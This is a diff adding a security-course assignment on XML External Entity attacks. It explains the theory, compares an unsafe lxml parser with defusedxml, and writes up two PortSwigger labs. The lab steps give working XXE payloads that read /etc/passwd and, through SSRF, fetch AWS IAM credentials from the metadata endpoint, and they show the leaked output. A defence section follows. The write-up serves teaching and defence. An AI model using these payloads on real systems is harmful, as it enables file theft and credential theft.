@@ -306,3 +306,253 @@ Response uniformity ensures the application returns an identical response regard
 Comprehensive audit logging records every password reset request with timestamp, source IP address, target email, and outcome (success/failure/rate-limited).
  
 **What it prevents:** When combined with a Security Information and Event Management (SIEM) system or a Web Application Firewall (WAF), these logs enable real-time detection of attack patterns — for example, alerting when a single IP submits more than 10 reset requests per hour, or when sequential OTP values are detected in rapid succession. WAF rules can automatically block offending IPs, throttle suspicious traffic, and flag anomalous behaviour for human review. Audit logs also provide forensic evidence after a breach, allowing security teams to reconstruct exactly which accounts were targeted, when, and from where — supporting incident response, regulatory compliance, and future hardening decisions.
+
+
+# Question 2: XML External Entity (XXE) Attacks
+## Part A — Theory & Parser Analysis (1 Mark)
+  
+## Part A(i) — XML, DTDs and External Entities (0.5 Mark)
+ 
+### Question
+In your own words, define XML, DTD, and an external entity. Then explain in 2–3 sentences why the combination of (a) an XML parser that resolves external entities by default and (b) a user-controlled XML input produces an XXE vulnerability.
+  
+**XML (Extensible Markup Language)** is a structured text format used to store and transport data, where elements are defined by custom tags (e.g., `<user><name>Alice</name></user>`). It is widely used in web services, file formats (such as DOCX and XLSX), and legacy enterprise APIs because it is both human-readable and machine-parseable.
+ 
+**A DTD (Document Type Definition)** is a schema declaration — embedded in or referenced by an XML document — that defines the allowed structure, elements, and entities within that document. DTDs can declare internal entities (simple text substitutions) or external entities that instruct the parser to fetch content from outside the document itself.
+ 
+**An external entity** is a special DTD construct that instructs the XML parser to fetch content from an external resource — such as a local file or a remote URL — and substitute it inline into the parsed document. The syntax for declaring one is:
+ 
+```xml
+<!DOCTYPE foo [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<data>&xxe;</data>
+```
+ 
+When the parser processes `&xxe;`, it reads the contents of `/etc/passwd` and inserts them into the document in place of the entity reference.
+ 
+### Why the Combination Produces an XXE Vulnerability
+ 
+An XXE vulnerability arises from two conditions occurring together. First, the XML parser is configured to resolve external entities by default — as many legacy parsers (such as lxml with default settings, or Java's `DocumentBuilderFactory`) do — meaning it will faithfully fetch any resource URI declared in a DTD without restriction. Second, the application passes user-controlled XML directly to that parser without sanitisation or DTD disabling, giving an attacker full control over the entity declarations. When these two conditions combine, an attacker can submit crafted XML that causes the server to read arbitrary local files (e.g., `/etc/passwd`, application config files with credentials), make internal network requests to systems behind the firewall (Server-Side Request Forgery), or trigger out-of-band data exfiltration — all using only the parser's own built-in functionality, with no exploit code required.
+  
+## Part A(ii) — Spot the Vulnerable Parser (0.5 Mark)
+ 
+### Question
+Below are two Python snippets that parse user-supplied XML. State which one is vulnerable, name the exact API call that makes it dangerous, and state what the safe alternative is for the other one.
+ 
+### The Two Snippets
+ 
+**Snippet A:**
+```python
+from lxml import etree
+parser = etree.XMLParser()   # default settings
+doc = etree.fromstring(user_xml, parser)
+```
+ 
+**Snippet B:**
+```python
+import defusedxml.ElementTree as ET
+doc = ET.fromstring(user_xml)
+```
+  
+**Snippet A is vulnerable.**
+ 
+The dangerous API call is `etree.XMLParser()` with default settings. By default, lxml's `XMLParser` has `resolve_entities=True` and does not disable DTD processing, meaning it will fetch and substitute any external entity declared in attacker-supplied XML. If a user submits XML containing a malicious external entity declaration (e.g., pointing to `file:///etc/passwd` or an internal network URL), the parser resolves it silently and returns the file contents embedded in the parsed document — giving the attacker arbitrary file read and potential SSRF capabilities.
+ 
+The exact vulnerable call is:
+```python
+parser = etree.XMLParser()  # resolve_entities=True by default — DANGEROUS
+```
+ 
+To fix Snippet A, the parser should be explicitly hardened:
+```python
+# Safe version of Snippet A
+parser = etree.XMLParser(
+    resolve_entities=False,   # Disable external entity resolution
+    no_network=True,          # Block network access from parser
+    dtd_validation=False      # Do not validate against DTDs
+)
+doc = etree.fromstring(user_xml, parser)
+```
+  
+**Snippet B is safe.**
+ 
+`defusedxml` is a hardened drop-in replacement for Python's standard XML libraries, specifically designed to prevent XXE and related attacks. It explicitly disables DTD processing, entity expansion, and external entity resolution by design. If any such construct is detected in the input, `defusedxml` raises a `DTDForbidden`, `EntitiesForbidden`, or `ExternalReferenceForbidden` exception rather than processing it. No additional configuration is needed — safety is the default.
+
+
+**Part B — Practical Exploitation & Part C — Defence**
+
+# **Part B — Practical Exploitation (3 Marks)**
+
+Two XXE exploitation techniques were demonstrated against live PortSwigger Web Security Academy labs. Both labs use a shop application with a 'Check stock' feature that parses XML input and returns unexpected values in the response, making it vulnerable to XXE injection.
+
+## **Lab 1 — Exploiting XXE to Retrieve Files (1.5 Marks)**
+
+**Lab URL:** https://portswigger.net/web-security/xxe/lab-exploiting-xxe-to-retrieve-files
+
+### **Objective**
+
+Inject an XML external entity into the stock-check request to make the server read and return the contents of /etc/passwd from its own filesystem.
+
+### **Step 1 — Identify the Vulnerable Endpoint**
+
+Navigated to a product page in the lab shop and located the 'Check stock' button. The feature sends an XML POST request to /product/stock with the following structure:
+
+POST /product/stock HTTP/2
+
+Content-Type: application/xml
+
+\<?xml version="1.0" encoding="UTF-8"?\>
+
+\<stockCheck\>
+
+  \<productId\>1\</productId\>
+
+  \<storeId\>1\</storeId\>
+
+\</stockCheck\>
+
+![alt text](<ss/Screenshot from 2026-05-24 21-20-32.png>)
+*Figure 1 — Product page showing the Check stock button that sends XML to /product/stock*
+
+### **Step 2 — Craft and Inject the XXE Payload**
+
+The original XML was replaced with a malicious payload declaring an external entity that references the server's /etc/passwd file. The entity is then referenced inside \<productId\> so the parser substitutes the file contents into the response:
+
+\<?xml version="1.0" encoding="UTF-8"?\>
+
+\<\!DOCTYPE foo \[\<\!ENTITY xxe SYSTEM "file:///etc/passwd"\>\]\>
+
+\<stockCheck\>
+
+  \<productId\>\&xxe;\</productId\>
+
+  \<storeId\>1\</storeId\>
+
+\</stockCheck\>
+
+![alt text](<ss/Screenshot from 2026-05-24 21-27-14.png>)
+*Figure 2 — XXE payload injected into the XML body in Burp Suite Repeater*
+
+### **Step 3 — Server Returns /etc/passwd Contents**
+
+After forwarding the modified request, the server returned an HTTP 400 response with the message 'Invalid product ID:' followed by the full contents of /etc/passwd, confirming successful file read via XXE:
+
+"Invalid product ID: root:x:0:0:root:/root:/bin/bash
+
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+
+bin:x:2:2:bin:/bin:/bin/sh
+
+sys:x:3:3:sys:/dev/null:/usr/sbin/nologin
+
+sync:x:4:65534:sync:/bin:/bin/sync
+
+games:x:5:60:games:/usr/games:/usr/sbin/nologin"
+
+![alt text](<ss/Screenshot from 2026-05-24 21-30-56.png>)
+*Figure 3 — Server response containing /etc/passwd file contents, confirming successful XXE file read*
+
+### **How It Was Solved**
+
+| Detail | Value |
+| :---- | :---- |
+| Vulnerability | XXE — External Entity File Read |
+| Endpoint | POST /product/stock |
+| Payload entity | \<\!ENTITY xxe SYSTEM "file:///etc/passwd"\> |
+| File retrieved | /etc/passwd |
+| Evidence | root:x:0:0:root:/root:/bin/bash visible in response |
+| Lab status | Solved |
+
+
+## **Lab 2 — Exploiting XXE to Perform SSRF Attacks (1.5 Marks)**
+
+**Lab URL:** https://portswigger.net/web-security/xxe/lab-exploiting-xxe-to-perform-ssrf
+
+### **Objective**
+
+Exploit the same XXE vulnerability to make the server perform an internal HTTP request (SSRF) to the AWS EC2 instance metadata endpoint at http://169.254.169.254/, retrieving sensitive IAM security credentials.
+
+### **Step 1 — Understand the SSRF Attack Vector**
+
+Instead of pointing the external entity at a local file, the payload references an internal HTTP URL. The XML parser makes an outbound HTTP request on behalf of the server to the target URL and substitutes the response into the parsed document. The AWS metadata endpoint at 169.254.169.254 is only accessible from within the cloud instance — making this an ideal SSRF target.
+
+### **Step 2 — Craft the SSRF XXE Payload**
+
+The following payload was sent directly to the /product/stock endpoint using curl:
+
+curl \-k \-X POST \\
+
+  https://\[lab-id\].web-security-academy.net/product/stock \\
+
+  \-H "Content-Type: application/xml" \\
+
+  \-d '\<?xml version="1.0" encoding="UTF-8"?\>
+
+\<\!DOCTYPE foo \[\<\!ENTITY xxe SYSTEM
+
+  "http://169.254.169.254/latest/meta-data/iam/security-credentials/admin"\>\]\>
+
+\<stockCheck\>
+
+  \<productId\>\&xxe;\</productId\>
+
+  \<storeId\>1\</storeId\>
+
+\</stockCheck\>'
+
+### **Step 3 — Server Returns AWS IAM Credentials**
+
+The server's XML parser fetched the internal metadata URL and returned the AWS IAM security credentials in the response, demonstrating full SSRF exploitation:
+
+"Invalid product ID: {
+
+  "Code" : "Success",
+
+  "LastUpdated" : "2026-05-24T15:34:54.773823945Z",
+
+  "Type" : "AWS-HMAC",
+
+  "AccessKeyId" : "kuIed6kxFWTlO7WXuaoQ",
+
+  "SecretAccessKey" : "vpPJlTKrbfAUfXJMUTYBN8b5a2UpaT6OF4G4RDao",
+
+  "Token" : "LDuZeSffIT5wCNZkww7WoPO58aFNLHRLNt...",
+
+  "Expiration" : "2032-05-22T15:34:54.773823945Z"
+
+}"
+
+![alt text](<ss/Screenshot from 2026-05-24 21-51-05.png>)
+*Figure 4 — curl response showing AWS IAM credentials leaked via XXE SSRF to 169.254.169.254*
+
+![alt text](<ss/Screenshot from 2026-05-24 21-52-30.png>)
+*Figure 5 — PortSwigger lab showing 'Solved' confirmation for XXE SSRF attack*
+
+### **How It Was Solved**
+
+| Detail | Value |
+| :---- | :---- |
+| Vulnerability | XXE — Server-Side Request Forgery (SSRF) |
+| Endpoint | POST /product/stock |
+| SSRF target | http://169.254.169.254/latest/meta-data/iam/security-credentials/admin |
+| Data leaked | AWS AccessKeyId, SecretAccessKey, Session Token |
+| Expiration | 2032-05-22T15:34:54Z |
+| Lab status | Solved |
+
+
+# **Part C — Defence Implementation (1 Mark)**
+
+The following defence methods address the XXE vulnerabilities demonstrated in Part B. Defences are applied at three levels: parser configuration, application architecture, and infrastructure.
+
+| Defence 1: Disable DTD Processing and External Entity Resolution |
+| :---- |
+| The most effective defence against XXE is to disable DTD processing entirely in the XML parser, which prevents any external entity declarations from being processed. For Python lxml (fixing Snippet A from Part A):   parser \= etree.XMLParser(resolve\_entities=False, no\_network=True, dtd\_validation=False)   doc \= etree.fromstring(user\_xml, parser) For Java (DocumentBuilderFactory):   factory.setFeature('http://apache.org/xml/features/disallow-doctype-decl', true);   factory.setFeature('http://xml.org/sax/features/external-general-entities', false); What it prevents: By disabling DTD processing, the parser rejects any XML containing DOCTYPE declarations, making XXE file read, SSRF, and blind XXE attacks impossible regardless of the payload used. |
+
+| Defence 2: Use a Safe XML Library (defusedxml) |
+| :---- |
+| Replace vulnerable XML parsers with hardened alternatives that are secure by default. In Python, defusedxml is a drop-in replacement for all standard XML libraries:   import defusedxml.ElementTree as ET   doc \= ET.fromstring(user\_xml)  \# Safe by default — no configuration needed defusedxml raises DTDForbidden, EntitiesForbidden, or ExternalReferenceForbidden exceptions if any dangerous construct is detected, rather than silently processing it. What it prevents: Eliminates XXE, Billion Laughs (XML bomb), and quadratic blowup attacks without requiring developers to manually configure parser options. Safe behaviour is the default, reducing the risk of misconfiguration. |
+
+| Defence 3: Input Validation and Least-Privilege Architecture |
+| :---- |
+| Apply strict input validation and adopt a least-privilege architecture to limit the impact of any XXE that does occur: Input Validation:   \- Reject XML input containing DOCTYPE, ENTITY, or SYSTEM keywords via regex or schema validation   \- Validate XML against a strict whitelist schema (XSD) before parsing   \- Accept only the specific fields needed (e.g., productId and storeId as plain integers) Least-Privilege Architecture:   \- Run the XML parser in a sandboxed process with no filesystem or network access   \- Block outbound HTTP requests from the application server at the firewall level   \- Restrict access to the AWS metadata endpoint (169.254.169.254) via IMDSv2 which requires a token   \- Apply the principle of least privilege to IAM roles — even if credentials are leaked, limit what they can do What it prevents: Input validation stops malicious XML before it reaches the parser. Least-privilege architecture ensures that even if XXE is triggered, the attacker cannot read sensitive files, make internal network requests, or use leaked credentials to cause significant damage. |
